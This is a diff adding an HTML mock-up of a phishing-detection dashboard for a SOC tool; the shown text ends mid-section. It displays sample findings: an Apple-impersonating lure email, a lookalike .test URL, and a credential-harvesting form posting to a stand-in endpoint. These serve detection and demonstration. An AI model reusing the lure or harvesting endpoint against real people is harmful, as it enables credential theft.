@@ -1,0 +1,488 @@
+<!DOCTYPE html><html class="light" lang="en"><head><meta charset="utf-8"><meta content="width=device-width, initial-scale=1, viewport-fit=cover" name="viewport"><title>Lookalike SOC Engine – Threat Scanner</title><meta content="web_dashboard" name="shell-type"><link href="https://fonts.googleapis.com" rel="preconnect"><link crossorigin="" href="https://fonts.gstatic.com" rel="preconnect"><link href="https://fonts.googleapis.com/css2?family=Hanken+Grotesk:wght@400;500;600;700&amp;family=JetBrains+Mono:wght@400;500;600&amp;family=Space+Grotesk:wght@500;600;700&amp;display=swap" rel="stylesheet"><link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&amp;display=swap" rel="stylesheet"><link rel="stylesheet" href="css/base.css"><script src="https://cdn.tailwindcss.com/3.4.17?plugins=forms,container-queries"></script><script src="js/tailwind-config.js"></script></head><body class="bg-[#FAF8F5] font-body-md text-slate-900 antialiased"><aside class="fixed left-0 top-0 h-screen w-64 bg-[#F5F2EB] border-r border-[#E6E0D6] z-50 flex flex-col justify-between shadow-[1px_0_12px_rgba(0,0,0,0.03)]"><div class="flex flex-col"><div class="h-16 px-space-md flex items-center justify-between border-b border-[#E6E0D6]/80 bg-[#FAF8F5]"><div class="flex items-center gap-space-sm min-w-0"><img alt="Lookalike Emblem" class="h-8 w-auto object-contain" src="assets/logo.png"><div class="flex flex-col truncate"><span class="font-headline-sm text-sm font-semibold text-slate-900 tracking-tight leading-none truncate">Lookalike</span><span class="font-code-sm text-[11px] text-slate-500 truncate mt-space-xs">SOC Engine</span></div></div><span class="font-code-sm text-[11px] px-2 py-0.5 rounded font-semibold bg-blue-50 border border-blue-200 text-blue-700">v2.4</span></div><div class="px-space-md py-space-sm"><div class="px-space-xs py-space-xs font-label-sm text-[11px] uppercase tracking-wider text-slate-400 font-bold">Operational Triage</div></div><nav class="flex flex-col gap-1 px-space-sm"><a class="flex items-center gap-space-sm px-space-md py-2 rounded text-slate-600 hover:bg-[#EAE4DA] hover:text-slate-900 transition-colors font-body-md text-sm" data-path="overview" href="#"><span class="material-symbols-outlined text-lg text-slate-500">dashboard</span><span>Overview</span></a><a aria-current="page" class="flex items-center gap-space-sm px-space-md py-2 rounded transition-all bg-white text-blue-700 font-semibold shadow-sm border border-[#E6E0D6]" data-path="threat-scanner" href="#"><span class="material-symbols-outlined text-lg text-blue-600">radar</span><span>Threat Scanner</span></a><a class="flex items-center gap-space-sm px-space-md py-2 rounded text-slate-600 hover:bg-[#EAE4DA] hover:text-slate-900 transition-colors font-body-md text-sm" data-path="nlp-evidence-analysis" href="#"><span class="material-symbols-outlined text-lg text-slate-500">psychology</span><span>NLP Evidence Analysis</span></a><a class="flex items-center gap-space-sm px-space-md py-2 rounded text-slate-600 hover:bg-[#EAE4DA] hover:text-slate-900 transition-colors font-body-md text-sm" data-path="brand-intelligence" href="#"><span class="material-symbols-outlined text-lg text-slate-500">verified_user</span><span>Brand Intelligence</span></a><a class="flex items-center gap-space-sm px-space-md py-2 rounded text-slate-600 hover:bg-[#EAE4DA] hover:text-slate-900 transition-colors font-body-md text-sm" data-path="credential-detection" href="#"><span class="material-symbols-outlined text-lg text-slate-500">lock_open</span><span>Credential Detection</span></a><a class="flex items-center gap-space-sm px-space-md py-2 rounded text-slate-600 hover:bg-[#EAE4DA] hover:text-slate-900 transition-colors font-body-md text-sm" data-path="threat-intelligence" href="#"><span class="material-symbols-outlined text-lg text-slate-500">hub</span><span>Threat Intelligence</span></a><a class="flex items-center gap-space-sm px-space-md py-2 rounded text-slate-600 hover:bg-[#EAE4DA] hover:text-slate-900 transition-colors font-body-md text-sm" data-path="model-performance" href="#"><span class="material-symbols-outlined text-lg text-slate-500">monitoring</span><span>Model Performance</span></a><a class="flex items-center gap-space-sm px-space-md py-2 rounded text-slate-600 hover:bg-[#EAE4DA] hover:text-slate-900 transition-colors font-body-md text-sm" data-path="scan-history" href="#"><span class="material-symbols-outlined text-lg text-slate-500">history</span><span>Scan History</span></a></nav></div><div class="flex flex-col border-t border-[#E6E0D6] bg-[#F0EBE2]"><nav class="px-space-sm py-space-xs"><a class="flex items-center gap-space-sm px-space-md py-2 rounded text-slate-600 hover:bg-[#E4DDD1] hover:text-slate-900 transition-colors font-body-md text-sm" data-path="settings" href="#"><span class="material-symbols-outlined text-lg text-slate-500">settings</span><span>Settings</span></a></nav><div class="px-space-md py-space-sm flex items-center justify-between gap-space-sm bg-[#EAE4DA] border-t border-[#E6E0D6]"><div class="flex items-center gap-space-sm min-w-0"><div class="relative flex-shrink-0"><img alt="Profile" class="w-8 h-8 rounded-full object-cover border border-[#D5CDBD]" src="assets/avatar-top.png"><span class="absolute bottom-0 right-0 w-2 h-2 rounded-full bg-emerald-500 ring-2 ring-white"></span></div><div class="flex flex-col truncate"><span class="font-headline-sm text-xs font-semibold text-slate-900 truncate">Mohit Rathore</span><span class="font-code-sm text-[11px] text-slate-500 truncate">Lead</span></div></div><span class="material-symbols-outlined text-slate-500 text-base cursor-pointer hover:text-slate-900">unfold_more</span></div></div></aside><div class="pl-64"><header class="fixed top-0 left-64 right-0 h-16 bg-white/95 backdrop-blur-md z-40 px-space-lg flex items-center justify-between gap-space-md border-b border-[#E6E0D6] shadow-[0_1px_4px_rgba(0,0,0,0.03)]"><div class="flex items-center gap-space-lg flex-1 max-w-2xl"><div class="relative w-full flex items-center bg-[#FAF8F5] border border-[#E6E0D6] rounded px-space-md py-1.5 focus-within:border-blue-500 focus-within:bg-white transition-all"><span class="material-symbols-outlined text-slate-400 text-lg mr-space-sm">search</span><input class="w-full bg-transparent font-code-sm text-code-sm text-slate-900 placeholder:text-slate-400 focus:outline-none" placeholder="Search domains, hashes, brands, emails..." type="text"><kbd class="font-code-sm text-[10px] bg-[#EAE4DA] text-slate-600 px-space-xs py-0.5 rounded leading-none border border-[#DED7CB]">⌘K</kbd></div><div class="hidden xl:flex items-center gap-space-xs px-2.5 py-1 rounded-full bg-emerald-50 border border-emerald-200"><span class="w-1.5 h-1.5 rounded-full bg-emerald-600 animate-pulse"></span><span class="font-code-sm text-[11px] font-semibold text-emerald-800">Active • 99.98% DistilBERT • 14ms</span></div></div><div class="flex items-center gap-space-md"><button class="flex items-center gap-space-xs bg-blue-600 hover:bg-blue-700 text-white font-headline-sm text-xs px-space-md py-2 rounded shadow-sm transition-all" type="button"><span class="material-symbols-outlined text-sm">bolt</span><span>Quick Scan</span></button><div class="relative flex items-center justify-center p-2 rounded hover:bg-[#FAF8F5] text-slate-600 hover:text-slate-900 cursor-pointer border border-transparent hover:border-[#E6E0D6] transition-colors"><span class="material-symbols-outlined text-xl">notifications</span><span class="absolute top-1.5 right-1.5 flex h-4 w-4 items-center justify-center rounded-full bg-red-600 text-white font-code-sm text-[10px] font-bold">3</span></div><div class="flex items-center gap-space-sm pl-space-xs cursor-pointer"><img alt="Profile" class="w-8 h-8 rounded-full object-cover border border-[#E6E0D6]" src="assets/avatar-side.png"><span class="material-symbols-outlined text-slate-500 text-base">expand_more</span></div></div></header><main class="w-full pt-16 bg-[#FAF8F5] min-h-screen"><div class="flex flex-col w-full">
+<!-- Operational Sub-Header & Live Breadcrumb Telemetry -->
+<section class="w-full bg-[#F5F1E9] border-b border-[#E6E0D6] px-margin-desktop py-space-md">
+<div class="flex flex-wrap items-center justify-between gap-space-md">
+<div class="flex items-center gap-space-md">
+<div class="w-2.5 h-2.5 rounded-full bg-red-600 animate-ping"></div>
+<div class="flex flex-col">
+<div class="flex items-center gap-space-sm">
+<span class="font-headline-md text-2xl text-slate-900 font-bold tracking-tight">Threat Scanner</span>
+<span class="font-code-sm text-[11px] px-2 py-0.5 rounded font-bold bg-red-100 text-red-700 border border-red-200">LIVE RECON ACTIVE</span>
+<span class="font-code-sm text-[11px] px-2 py-0.5 rounded font-medium bg-white text-slate-700 border border-[#E6E0D6]">SESSION: #TR-9827-SOC3</span>
+</div>
+<p class="font-body-sm text-xs text-slate-600 mt-0.5">Multimodal neural inspection: lexical entropy, transformer NLP heuristics, and synthetic brand computer vision.</p>
+</div>
+</div>
+<div class="flex items-center gap-space-md">
+<div class="hidden lg:flex items-center gap-space-md bg-white border border-[#E6E0D6] px-space-md py-1.5 rounded shadow-sm">
+<div class="flex flex-col text-right">
+<span class="font-label-sm text-[10px] text-slate-400 uppercase tracking-wider font-semibold">Edge Cluster</span>
+<span class="font-code-sm text-xs font-semibold text-slate-800">us-east-quarantine-04</span>
+</div>
+<div class="w-px h-6 bg-[#E6E0D6]"></div>
+<div class="flex flex-col text-right">
+<span class="font-label-sm text-[10px] text-slate-400 uppercase tracking-wider font-semibold">Global Heuristic Version</span>
+<span class="font-code-sm text-xs font-semibold text-emerald-700">v4.19.8-prod</span>
+</div>
+</div>
+<div class="flex items-center gap-space-xs">
+<button class="flex items-center gap-space-xs bg-white hover:bg-[#FAF8F5] border border-[#E6E0D6] text-slate-700 px-space-md py-2 rounded transition-colors font-headline-sm text-xs font-medium shadow-sm" type="button">
+<span class="material-symbols-outlined text-sm">history</span>
+<span>Batch Archive</span>
+</button>
+<button class="flex items-center gap-space-xs bg-blue-600 hover:bg-blue-700 text-white px-space-md py-2 rounded transition-colors font-headline-sm text-xs font-medium shadow-sm" type="button">
+<span class="material-symbols-outlined text-sm">autorenew</span>
+<span>Flush Inference Cache</span>
+</button>
+</div>
+</div>
+</div>
+</section>
+<div class="w-full px-margin-desktop py-space-lg space-y-space-lg">
+<!-- Top Interactive Ingestion Deck (Modes: URL, Email, Visual) -->
+<section class="w-full bg-white border border-[#E6E0D6] rounded-xl shadow-[0_2px_8px_rgba(0,0,0,0.04)] p-space-lg">
+<!-- Mode Tabs Navigation -->
+<div class="flex flex-wrap items-center justify-between gap-space-md pb-space-md border-b border-[#EAE4DA]">
+<div class="flex items-center gap-1.5 bg-[#FAF8F5] p-1 rounded-lg border border-[#E6E0D6]" id="scan-mode-tabs">
+<button class="flex items-center gap-space-xs px-space-md py-1.5 rounded bg-blue-600 text-white font-headline-sm text-xs font-semibold transition-all shadow-sm" id="tab-btn-url" onclick="switchScannerMode('url')">
+<span class="material-symbols-outlined text-sm">link</span>
+<span>Target URL Vector</span>
+<span class="font-code-sm text-[10px] px-1.5 py-0.2 rounded bg-white/20 text-white font-semibold">ACTIVE</span>
+</button>
+<button class="flex items-center gap-space-xs px-space-md py-1.5 rounded text-slate-600 hover:text-slate-900 hover:bg-[#ECE6DC] font-headline-sm text-xs font-medium transition-all" id="tab-btn-email" onclick="switchScannerMode('email')">
+<span class="material-symbols-outlined text-sm">mail</span>
+<span>Raw Inbound Mail Body</span>
+<span class="font-code-sm text-[10px] px-1 rounded bg-[#EAE4DA] text-slate-700 font-semibold">RFC-822</span>
+</button>
+<button class="flex items-center gap-space-xs px-space-md py-1.5 rounded text-slate-600 hover:text-slate-900 hover:bg-[#ECE6DC] font-headline-sm text-xs font-medium transition-all" id="tab-btn-visual" onclick="switchScannerMode('visual')">
+<span class="material-symbols-outlined text-sm">image_search</span>
+<span>Viewport Screenshot &amp; OCR</span>
+<span class="font-code-sm text-[10px] px-1 rounded bg-purple-100 text-purple-700 font-semibold">CV2 MATCH</span>
+</button>
+</div>
+<div class="flex items-center gap-space-md">
+<label class="flex items-center gap-space-xs cursor-pointer">
+<input checked="" id="opt-deep-sandbox" class="accent-blue-600 rounded w-3.5 h-3.5" type="checkbox">
+<span class="font-code-sm text-xs text-slate-600 font-medium">Live Web Sandbox Capture</span>
+</label>
+<label class="flex items-center gap-space-xs cursor-pointer">
+<input checked="" id="opt-live-dns" class="accent-blue-600 rounded w-3.5 h-3.5" type="checkbox">
+<span class="font-code-sm text-xs text-slate-600 font-medium">Live DNS &amp; Auth Lookup</span>
+</label>
+</div>
+</div>
+<!-- Mode 1: URL Analysis View -->
+<div class="space-y-space-md pt-space-sm" id="mode-panel-url">
+<div class="flex flex-col lg:flex-row items-stretch gap-space-sm">
+<div class="flex-1 flex items-center bg-[#FAF8F5] border border-[#E6E0D6] rounded-lg px-space-md py-2 focus-within:border-blue-500 focus-within:bg-white transition-all shadow-inner">
+<span class="font-code-sm text-[11px] font-bold text-red-700 px-space-xs py-0.5 rounded bg-red-100 border border-red-200 mr-space-sm uppercase">Untrusted</span>
+<span class="material-symbols-outlined text-slate-400 text-lg mr-space-xs">public</span>
+<input class="w-full bg-transparent font-code-md text-sm font-semibold text-slate-900 placeholder:text-slate-400 focus:outline-none" id="target-url-input" type="text" value="https://secure-login.apple-verification.test/auth/recovery?auth_session=8f7a119bc2">
+<button class="text-slate-400 hover:text-slate-600 px-space-xs transition-colors" onclick="document.getElementById('target-url-input').value=''">
+<span class="material-symbols-outlined text-sm">cancel</span>
+</button>
+</div>
+<button class="flex items-center justify-center gap-space-xs bg-blue-600 hover:bg-blue-700 text-white font-headline-sm text-sm font-semibold px-space-lg py-2.5 rounded-lg transition-all shadow-md active:scale-95" type="button">
+<span class="material-symbols-outlined text-base">bolt</span>
+<span>Execute Multimodal Scan</span>
+</button>
+</div>
+<!-- Real-time Network & Certificate Pre-Inspection Badges -->
+<div class="grid grid-cols-2 md:grid-cols-4 gap-space-sm font-code-sm text-xs">
+<div class="flex items-center justify-between bg-[#FAF8F5] border border-[#E6E0D6] p-space-sm rounded">
+<span class="text-slate-500 font-medium">TLS/SSL Authority:</span>
+<span class="text-red-700 font-bold flex items-center gap-1">
+<span class="material-symbols-outlined text-xs text-red-600">gpp_bad</span>
+              Self-Signed (Untrusted)
+            </span>
+</div>
+<div class="flex items-center justify-between bg-[#FAF8F5] border border-[#E6E0D6] p-space-sm rounded">
+<span class="text-slate-500 font-medium">Domain Age / Reg:</span>
+<span class="text-red-700 font-bold flex items-center gap-1">
+<span class="material-symbols-outlined text-xs text-red-600">schedule</span>
+              3 days, 14 hours ago
+            </span>
+</div>
+<div class="flex items-center justify-between bg-[#FAF8F5] border border-[#E6E0D6] p-space-sm rounded">
+<span class="text-slate-500 font-medium">Autonomous System:</span>
+<span class="text-slate-800 font-bold flex items-center gap-1">
+<span class="material-symbols-outlined text-xs text-slate-500">dns</span>
+              AS64496 (High-Risk VPS)
+            </span>
+</div>
+<div class="flex items-center justify-between bg-[#FAF8F5] border border-[#E6E0D6] p-space-sm rounded">
+<span class="text-slate-500 font-medium">Entropy Lexical:</span>
+<span class="text-red-700 font-bold flex items-center gap-1">
+<span class="material-symbols-outlined text-xs text-red-600">analytics</span>
+              4.89 (High Randomness)
+            </span>
+</div>
+</div>
+</div>
+<!-- Mode 2: Email Analysis View (Hidden by default, switched via JS) -->
+<div class="hidden space-y-space-md pt-space-sm" id="mode-panel-email">
+<div class="grid grid-cols-1 md:grid-cols-2 gap-space-md">
+<div class="space-y-space-xs">
+<label class="font-label-sm text-[10px] text-slate-500 uppercase tracking-wider font-bold">Envelope Sender Header (From)</label>
+<input id="email-from-input" type="text" class="w-full bg-[#FEF2F2] border border-red-200 p-space-sm rounded font-code-sm text-xs font-semibold text-red-700 focus:outline-none focus:border-blue-500" value="&quot;Apple Security&quot; &lt;support@account-recovery-notice.test&gt;">
+</div>
+<div class="space-y-space-xs">
+<label class="font-label-sm text-[10px] text-slate-500 uppercase tracking-wider font-bold">RFC-2822 Subject Line</label>
+<input id="email-subject-input" type="text" class="w-full bg-[#FAF8F5] border border-[#E6E0D6] p-space-sm rounded font-code-sm text-xs font-semibold text-slate-900 focus:outline-none focus:border-blue-500" value="Urgent: Your account credentials have been restricted">
+</div>
+</div>
+<div class="space-y-space-xs">
+<div class="flex flex-wrap items-center justify-between gap-2">
+<label class="font-label-sm text-[10px] text-slate-500 uppercase tracking-wider font-bold">Raw Inbound Body or Full .EML Source</label>
+<div class="flex items-center gap-2">
+<button id="upload-eml-btn" type="button" class="px-2.5 py-1 bg-white border border-[#E6E0D6] hover:bg-[#FAF8F5] text-slate-700 font-code-sm text-[11px] font-semibold rounded shadow-sm">Upload .eml File</button>
+<button id="exec-email-scan-btn" type="button" class="flex items-center gap-1 px-3 py-1 bg-blue-600 hover:bg-blue-700 text-white font-headline-sm text-xs font-semibold rounded shadow-sm"><span class="material-symbols-outlined text-sm">bolt</span><span>Scan Email</span></button>
+</div>
+</div>
+<textarea id="email-body-input" rows="4" class="w-full p-space-md bg-[#FAF8F5] border border-[#E6E0D6] rounded-lg font-code-sm text-xs text-slate-800 leading-relaxed focus:outline-none focus:border-blue-500">Dear Valued Customer,
+
+We detected unauthorized access attempts from IP: 198.51.100.44 on your primary profile. Immediate verification required within 24 hours or access will be permanently locked. Access our secure portal to re-confirm identity and PIN immediately: https://secure-login.apple-verification.test/auth/recovery</textarea>
+</div>
+</div>
+<!-- Mode 3: Visual Analysis View (Hidden by default, switched via JS) -->
+<div class="hidden space-y-space-md pt-space-sm" id="mode-panel-visual">
+<div class="grid grid-cols-1 lg:grid-cols-12 gap-space-md">
+<div class="lg:col-span-5 flex flex-col justify-center items-center bg-[#FAF8F5] border-2 border-dashed border-[#DED7CB] p-space-lg rounded-lg text-center">
+<span class="material-symbols-outlined text-4xl text-blue-600 mb-space-sm">cloud_upload</span>
+<span class="font-headline-sm text-base font-semibold text-slate-900">Drop Telemetry Screenshot</span>
+<span class="font-body-sm text-xs text-slate-500 mt-1">Accepts PNG, JPEG, WEBP, or URL list (.txt/.csv)</span>
+<input id="visual-url-input" type="text" placeholder="Optional landing URL (for brand-domain mismatch check)" class="mt-space-sm w-full bg-white border border-[#E6E0D6] rounded px-2.5 py-1.5 font-code-sm text-xs">
+<button class="mt-space-sm px-space-md py-1.5 bg-white border border-[#E6E0D6] hover:bg-[#FAF8F5] text-slate-800 font-headline-sm text-xs font-semibold rounded shadow-sm" type="button">Select File</button>
+</div>
+<div class="lg:col-span-7 bg-[#FAF8F5] border border-[#E6E0D6] p-space-md rounded-lg flex flex-col sm:flex-row gap-space-md items-center">
+<div class="relative w-48 h-32 rounded overflow-hidden flex-shrink-0 bg-slate-100 border border-[#E6E0D6]">
+<img id="visual-preview-img" class="w-full h-full object-cover" data-alt="Viewport screenshot preview" src="assets/visual-placeholder.svg">
+<span id="visual-preview-badge" class="absolute top-1 left-1 font-code-sm text-[9px] bg-red-600 text-white font-bold px-1.5 py-0.5 rounded shadow">READY FOR CV</span>
+</div>
+<div id="visual-preview-info" class="space-y-space-xs min-w-0">
+<span class="font-label-sm text-[10px] text-blue-600 uppercase tracking-wider font-bold">YOLO11n + RTMDet-M Vision</span>
+<p class="font-headline-sm text-sm font-semibold text-slate-900">Upload a webpage screenshot to detect forms &amp; brand logos</p>
+<p class="font-body-sm text-xs text-slate-600">Runs YOLO11n form localization, RTMDet-M 609-class brand logo detection, and brand-vs-domain mismatch verification on the backend.</p>
+</div>
+</div>
+</div>
+</div>
+</section>
+<!-- Multimodal AI Pipeline Sequence Status HUD -->
+<section class="w-full bg-white border border-[#E6E0D6] rounded-xl p-space-md shadow-[0_2px_8px_rgba(0,0,0,0.03)]">
+<div class="flex items-center justify-between pb-space-sm border-b border-[#EAE4DA]">
+<div class="flex items-center gap-space-sm">
+<span class="material-symbols-outlined text-purple-600 text-base">neurology</span>
+<span class="font-label-sm text-xs font-bold text-slate-800 uppercase tracking-wider">Multimodal AI Inspection Pipeline Execution Tree</span>
+</div>
+<div class="flex items-center gap-space-md font-code-sm text-xs text-slate-600">
+<span>Batch: <strong class="text-blue-700 font-bold">#8492-AX</strong></span>
+<span class="hidden md:inline text-slate-300">|</span>
+<span>Engine: <strong class="text-purple-700 font-bold">DistilBERT-Lookalike-v2.3</strong></span>
+<span class="hidden md:inline text-slate-300">|</span>
+<span>Latency: <strong class="text-emerald-700 font-bold">248ms</strong></span>
+</div>
+</div>
+<!-- Pipeline Steps Graphic -->
+<div class="grid grid-cols-2 md:grid-cols-4 xl:grid-cols-7 gap-2 pt-space-sm">
+<!-- Step 1 -->
+<div class="flex flex-col p-2.5 rounded-lg bg-[#FAF8F5] border border-[#E6E0D6]">
+<div class="flex items-center justify-between mb-1">
+<span class="font-code-sm text-[10px] text-slate-400 font-bold">STAGE 01</span>
+<span class="material-symbols-outlined text-emerald-600 text-sm">check_circle</span>
+</div>
+<span class="font-headline-sm text-xs font-bold text-slate-900 truncate">Input Validation</span>
+<span class="font-code-sm text-[10px] font-semibold text-emerald-700 mt-0.5">RFC Compliance OK</span>
+</div>
+<!-- Step 2 -->
+<div class="flex flex-col p-2.5 rounded-lg bg-[#FAF8F5] border border-[#E6E0D6]">
+<div class="flex items-center justify-between mb-1">
+<span class="font-code-sm text-[10px] text-slate-400 font-bold">STAGE 02</span>
+<span class="material-symbols-outlined text-emerald-600 text-sm">check_circle</span>
+</div>
+<span class="font-headline-sm text-xs font-bold text-slate-900 truncate">Tokenization</span>
+<span class="font-code-sm text-[10px] font-semibold text-emerald-700 mt-0.5">BPE WordPiece Done</span>
+</div>
+<!-- Step 3 -->
+<div class="flex flex-col p-2.5 rounded-lg bg-[#FAF8F5] border border-[#E6E0D6]">
+<div class="flex items-center justify-between mb-1">
+<span class="font-code-sm text-[10px] text-slate-400 font-bold">STAGE 03</span>
+<span class="material-symbols-outlined text-emerald-600 text-sm">check_circle</span>
+</div>
+<span class="font-headline-sm text-xs font-bold text-slate-900 truncate">DistilBERT NLP</span>
+<span class="font-code-sm text-[10px] font-semibold text-red-600 mt-0.5">High Deception Hit</span>
+</div>
+<!-- Step 4 -->
+<div class="flex flex-col p-2.5 rounded-lg bg-[#FAF8F5] border border-[#E6E0D6]">
+<div class="flex items-center justify-between mb-1">
+<span class="font-code-sm text-[10px] text-slate-400 font-bold">STAGE 04</span>
+<span class="material-symbols-outlined text-emerald-600 text-sm">check_circle</span>
+</div>
+<span class="font-headline-sm text-xs font-bold text-slate-900 truncate">Token Evidence</span>
+<span class="font-code-sm text-[10px] font-semibold text-red-600 mt-0.5">Urgency Heuristics</span>
+</div>
+<!-- Step 5 -->
+<div class="flex flex-col p-2.5 rounded-lg bg-[#FAF8F5] border border-[#E6E0D6]">
+<div class="flex items-center justify-between mb-1">
+<span class="font-code-sm text-[10px] text-slate-400 font-bold">STAGE 05</span>
+<span class="material-symbols-outlined text-emerald-600 text-sm">check_circle</span>
+</div>
+<span class="font-headline-sm text-xs font-bold text-slate-900 truncate">Visual Logo Match</span>
+<span class="font-code-sm text-[10px] font-semibold text-red-600 mt-0.5">Brand Clone 96.2%</span>
+</div>
+<!-- Step 6 -->
+<div class="flex flex-col p-2.5 rounded-lg bg-[#FAF8F5] border border-[#E6E0D6]">
+<div class="flex items-center justify-between mb-1">
+<span class="font-code-sm text-[10px] text-slate-400 font-bold">STAGE 06</span>
+<span class="material-symbols-outlined text-emerald-600 text-sm">check_circle</span>
+</div>
+<span class="font-headline-sm text-xs font-bold text-slate-900 truncate">Multimodal Score</span>
+<span class="font-code-sm text-[10px] font-semibold text-red-600 mt-0.5">Critical 0.94 Alpha</span>
+</div>
+<!-- Step 7 -->
+<div class="flex flex-col p-2.5 rounded-lg bg-[#FAF8F5] border border-[#E6E0D6]">
+<div class="flex items-center justify-between mb-1">
+<span class="font-code-sm text-[10px] text-slate-400 font-bold">STAGE 07</span>
+<span class="material-symbols-outlined text-emerald-600 text-sm">task_alt</span>
+</div>
+<span class="font-headline-sm text-xs font-bold text-slate-900 truncate">Forensic Verdict</span>
+<span class="font-code-sm text-[10px] font-semibold text-purple-700 mt-0.5">Report #TR-09827</span>
+</div>
+</div>
+</section>
+<!-- Main Threat Assessment Split Workspace -->
+<div class="grid grid-cols-1 lg:grid-cols-12 gap-space-lg items-start">
+<!-- Left Column: Forensic Evidence & Detailed Explainable AI Artifacts (7 Cols) -->
+<div class="lg:col-span-7 space-y-space-md">
+<div class="flex items-center justify-between">
+<div class="flex items-center gap-space-xs">
+<span class="material-symbols-outlined text-blue-600 text-xl">psychology_alt</span>
+<span class="font-headline-sm text-lg font-bold text-slate-900">Why was this flagged? (Explainable AI)</span>
+</div>
+<span class="font-code-sm text-xs text-slate-500 font-medium">4 Contributing Vectors Detected</span>
+</div>
+<!-- Evidence Card 1: Brand Domain Mismatch -->
+<div class="bg-white border border-[#E6E0D6] rounded-xl p-space-md shadow-sm transition-all hover:border-[#D5CDBD] hover:shadow-md">
+<div class="flex items-start justify-between gap-space-sm mb-space-xs">
+<div class="flex flex-wrap items-center gap-space-xs">
+<span class="font-code-sm text-[11px] font-bold px-2 py-0.5 rounded bg-red-100 text-red-700 border border-red-200">CRITICAL SEVERITY</span>
+<span class="font-code-sm text-[11px] font-semibold px-2 py-0.5 rounded bg-purple-50 text-purple-700 border border-purple-200">VISION + DNS</span>
+<span class="font-headline-sm text-base font-bold text-slate-900">Brand-Domain Mismatch</span>
+</div>
+<span class="font-code-sm text-xs font-bold text-red-700 px-2 py-0.5 bg-red-50 border border-red-200 rounded">-35 pts</span>
+</div>
+<p class="font-body-md text-sm text-slate-700 leading-relaxed">
+            Target page visually renders trademarked Apple corporate identity (verified via SIFT / YOLOv8 logo weights at 96.2% confidence), but canonical host <code class="font-code-sm text-xs text-slate-900 bg-[#FAF8F5] border border-[#E6E0D6] px-1.5 py-0.5 rounded font-semibold">apple-verification.test</code> does not belong to authorized WHOIS registrant Apple Inc. Registered via anonymous privacy gateway.
+          </p>
+<div class="mt-space-sm pt-space-xs flex items-center justify-between font-code-sm text-xs text-slate-500 border-t border-[#F0EBE2]">
+<span>Authoritative Entity: Apple Inc. (Autonomous System 714)</span>
+<span class="text-red-700 font-bold">Domain Spoof Probability: 99.4%</span>
+</div>
+</div>
+<!-- Evidence Card 2: Credential Harvesting Form Discovered -->
+<div class="bg-white border border-[#E6E0D6] rounded-xl p-space-md shadow-sm transition-all hover:border-[#D5CDBD] hover:shadow-md">
+<div class="flex items-start justify-between gap-space-sm mb-space-xs">
+<div class="flex flex-wrap items-center gap-space-xs">
+<span class="font-code-sm text-[11px] font-bold px-2 py-0.5 rounded bg-red-100 text-red-700 border border-red-200">CRITICAL SEVERITY</span>
+<span class="font-code-sm text-[11px] font-semibold px-2 py-0.5 rounded bg-blue-50 text-blue-700 border border-blue-200">DOM STRUCTURAL PARSER</span>
+<span class="font-headline-sm text-base font-bold text-slate-900">Credential Harvesting Form Discovered</span>
+</div>
+<span class="font-code-sm text-xs font-bold text-red-700 px-2 py-0.5 bg-red-50 border border-red-200 rounded">-25 pts</span>
+</div>
+<p class="font-body-md text-sm text-slate-700 leading-relaxed">
+            Headless crawler identified sensitive <code class="font-code-sm text-xs text-slate-900 bg-[#FAF8F5] border border-[#E6E0D6] px-1.5 py-0.5 rounded font-semibold">&lt;input type="password"&gt;</code> and two-factor code fields dispatching via unencrypted HTTP cross-origin payload to an untrusted external sink:
+          </p>
+<div class="mt-space-xs p-2 rounded bg-red-50/70 border border-red-200 font-code-sm text-xs text-red-700 truncate font-semibold">
+            POST -&gt; https://api-harvest.darknode.test/collect/submit_creds.php
+          </div>
+</div>
+<!-- Evidence Card 3: High Urgency & Psychological Coercion -->
+<div class="bg-white border border-[#E6E0D6] rounded-xl p-space-md shadow-sm transition-all hover:border-[#D5CDBD] hover:shadow-md">
+<div class="flex items-start justify-between gap-space-sm mb-space-xs">
+<div class="flex flex-wrap items-center gap-space-xs">
+<span class="font-code-sm text-[11px] font-bold px-2 py-0.5 rounded bg-amber-100 text-amber-800 border border-amber-200">WARNING LEVEL</span>
+<span class="font-code-sm text-[11px] font-semibold px-2 py-0.5 rounded bg-emerald-50 text-emerald-800 border border-emerald-200">NLP DISTILBERT</span>
+<span class="font-headline-sm text-base font-bold text-slate-900">High Urgency &amp; Psychological Coercion</span>
+</div>
+<span class="font-code-sm text-xs font-bold text-amber-800 px-2 py-0.5 bg-amber-50 border border-amber-200 rounded">-18 pts</span>
+</div>
+<p class="font-body-md text-sm text-slate-700 leading-relaxed">
+            NLP transformer calculated an artificial urgency sentiment ratio of <strong class="text-slate-900 font-bold">0.892</strong>. Flagged active lexical tokens: <span class="text-slate-900 bg-[#FAF8F5] border border-[#E6E0D6] px-1.5 py-0.5 rounded font-code-sm text-xs font-semibold">"restricted within 24 hours"</span>, <span class="text-slate-900 bg-[#FAF8F5] border border-[#E6E0D6] px-1.5 py-0.5 rounded font-code-sm text-xs font-semibold">"immediate verification required"</span>, and <span class="text-slate-900 bg-[#FAF8F5] border border-[#E6E0D6] px-1.5 py-0.5 rounded font-code-sm text-xs font-semibold">"unauthorized access alert"</span>.
+          </p>
+</div>
+<!-- Evidence Card 4: Homoglyph & Typosquatting Pattern -->
+<div class="bg-white border border-[#E6E0D6] rounded-xl p-space-md shadow-sm transition-all hover:border-[#D5CDBD] hover:shadow-md">
+<div class="flex items-start justify-between gap-space-sm mb-space-xs">
+<div class="flex flex-wrap items-center gap-space-xs">
+<span class="font-code-sm text-[11px] font-bold px-2 py-0.5 rounded bg-amber-100 text-amber-800 border border-amber-200">WARNING LEVEL</span>
+<span class="font-code-sm text-[11px] font-semibold px-2 py-0.5 rounded bg-blue-50 text-blue-700 border border-blue-200">URL FEATURE EXTRACTOR</span>
+<span class="font-headline-sm text-base font-bold text-slate-900">Homoglyph &amp; Typosquatting Pattern</span>
+</div>
+<span class="font-code-sm text-xs font-bold text-amber-800 px-2 py-0.5 bg-amber-50 border border-amber-200 rounded">-16 pts</span>
+</div>
+<p class="font-body-md text-sm text-slate-700 leading-relaxed">
+            Lexical decomposition detected nested sub-domain masking designed to circumvent mobile browser address bar truncation: Host label utilizes trademark anchor separated by hyphen delimiters.
+          </p>
+</div>
+<!-- Live Payload / DOM Sniffer Recessed Console -->
+<div class="p-space-md bg-[#FAF8F5] border border-[#E6E0D6] rounded-xl shadow-inner">
+<div class="flex items-center justify-between mb-space-sm">
+<div class="flex items-center gap-space-xs">
+<span class="material-symbols-outlined text-slate-500 text-sm">terminal</span>
